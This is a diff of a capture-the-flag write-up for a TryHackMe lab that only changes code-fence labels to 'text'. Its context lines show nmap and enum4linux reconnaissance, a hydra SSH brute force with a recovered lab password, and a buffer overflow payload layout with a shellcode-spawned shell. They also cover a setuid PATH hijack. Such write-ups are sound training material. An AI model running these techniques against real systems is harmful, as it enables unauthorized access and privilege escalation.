@@ -48,7 +48,7 @@ nmap -sVC -p22,139,445 $TARGET -oN service
 ```
 
 **Output:**
-```
+```text
 PORT    STATE SERVICE     VERSION
 22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu
 139/tcp open  netbios-ssn Samba 4.7.6
@@ -70,7 +70,7 @@ enum4linux -r $TARGET
 ```
 
 **Users discovered:**
-```
+```text
 kel
 des
 tryhackme
@@ -88,7 +88,7 @@ hydra -l tryhackme -P /usr/share/wordlists/rockyou.txt ssh://$TARGET -t 4
 ```
 
 **Credentials found:**
-```
+```text
 login: tryhackme
 password: thebest
 ```
@@ -108,7 +108,7 @@ find / -perm -4000 -type f 2>/dev/null
 ```
 
 **Output:**
-```
+```text
 /usr/bin/find
 /usr/bin/chfn
 ```
@@ -203,7 +203,7 @@ run
 # paste pattern here
 ```
 
-```
+```text
 Program received signal SIGSEGV, Segmentation fault.
 (gdb) info registers rbp
 rbp   0x4134754133754132
@@ -229,7 +229,7 @@ run < <(python3 -c "import sys; sys.stdout.buffer.write(b'A'*608 + b'B'*8 + b'C'
 x/4xg $rsp
 ```
 
-```
+```text
 0x7fffffffe498: 0x4343434343434343   <-- C's at RSP = we control RIP ✅
 ```
 
@@ -258,7 +258,7 @@ Set a breakpoint at the `ret` instruction of `foo` to inspect the live stack:
 
 **Payload layout:**
 
-```
+```text
 ┌─────────────────────────────────────────────────────────────────────┐
 │  NOP sled (200)  │  Shellcode (24)  │  Junk (384)  │ RBP │  RIP   │
 │                  608 bytes (offset)                 │  8  │   8    │
@@ -327,7 +327,7 @@ python3 exploit.py
 The trailing `cat` keeps stdin open so commands typed after the overflow reach the shell.
 
 **Output:**
-```
+```text
 Enter some string:
 $ whoami
 kel
@@ -414,7 +414,7 @@ which ps
 ```
 
 **What happens internally:**
-```
+```text
 exe (setuid → root)
  └─ system("ps")
      └─ shell searches $PATH left to right
